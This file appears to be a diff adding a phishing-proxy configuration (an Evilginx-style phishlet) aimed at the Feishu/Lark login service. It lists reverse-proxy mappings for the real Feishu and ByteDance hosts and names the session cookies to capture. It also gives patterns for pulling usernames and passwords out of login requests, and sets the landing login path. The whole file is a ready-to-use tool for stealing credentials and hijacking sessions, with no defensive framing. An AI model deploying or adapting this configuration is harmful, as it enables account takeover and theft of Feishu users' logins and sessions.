@@ -1,0 +1,46 @@
+name: 'feishu'
+author: '@b4c'
+min_ver: '1.0.0'
+proxy_hosts:
+  - { phish_sub: "accounts", orig_sub: "accounts", domain: "feishu.cn", session: true, is_landing: true, auto_filter: true}
+  - { phish_sub: "www", orig_sub: "www", domain: "feishu.cn", session: true, is_landing: false, auto_filter: true}
+  - { phish_sub: "internal-api-lark-api", orig_sub: "internal-api-lark-api", domain: "feishu.cn", session: false, is_landing: false, auto_filter: true}
+  - { phish_sub: "internal-api-security", orig_sub: "internal-api-security", domain: "feishu.cn", session: false, is_landing: false, auto_filter: true}
+  - { phish_sub: "internal-api", orig_sub: "internal-api", domain: "feishu.cn", session: false, is_landing: false, auto_filter: true}
+  - { phish_sub: "lf-cdn-tos", orig_sub: "lf-cdn-tos", domain: "bytescm.com", session: false, is_landing: false, auto_filter: true}
+  - { phish_sub: "lf3-short", orig_sub: "lf3-short", domain: "ibytedapm.com", session: false, is_landing: false, auto_filter: true}
+  - { phish_sub: "mcs-bd", orig_sub: "mcs-bd", domain: "feishu.cn", session: false, is_landing: false, auto_filter: true}
+  - { phish_sub: "sf3-scmcdn-cn", orig_sub: "sf3-scmcdn-cn", domain: "feishucdn.com", session: false, is_landing: false, auto_filter: true}
+  - { phish_sub: "slardar-bd", orig_sub: "slardar-bd", domain: "feishu.cn", session: false, is_landing: false, auto_filter: true}
+  - { phish_sub: "chatest", orig_sub: "gz5ic6wc6p", domain: "feishu.cn", session: true, is_landing: false, auto_filter: true}
+  
+sub_filters:
+  - { triggers_on: "accounts.feishu.cn", orig_sub: "accounts", domain: "feishu.cn", search: "https://{hostname}", replace: "https://{hostname}", mimes: ["text/html", "application/json", "application/javascript", "application/x-javascript", text/javascript], redirect_only: true }
+  - { triggers_on: "www.feishu.cn", orig_sub: "www", domain: "feishu.cn", search: "https://{hostname}", replace: "https://{hostname}", mimes: ["text/html", "application/json", "application/javascript", "application/x-javascript", text/javascript], redirect_only: true }
+
+auth_tokens:     
+  - domain: '.feishu.cn'
+    keys: ['session','login_recently','session_list']
+    type: 'cookie'
+    
+credentials:
+  username:
+    key: ''
+    search: '"credential":"([^"]*)'
+    type: 'json'
+  password:
+    key: 'passwd'
+    search: '(.*)'
+    type: 'post'   
+
+login:
+  domain: "accounts.feishu.cn"
+  path: "/accounts/page/login?app_id=11&no_trap=1&redirect_uri=https%3A%2F%2Fwww.fs.com%2Flogin_redirect"
+
+#auth_urls:
+#  - "/api/user/tenant*"
+#  - "/accounts/web/user*"
+#  - "/accounts/app*"
+force_post:
+
+js_inject:
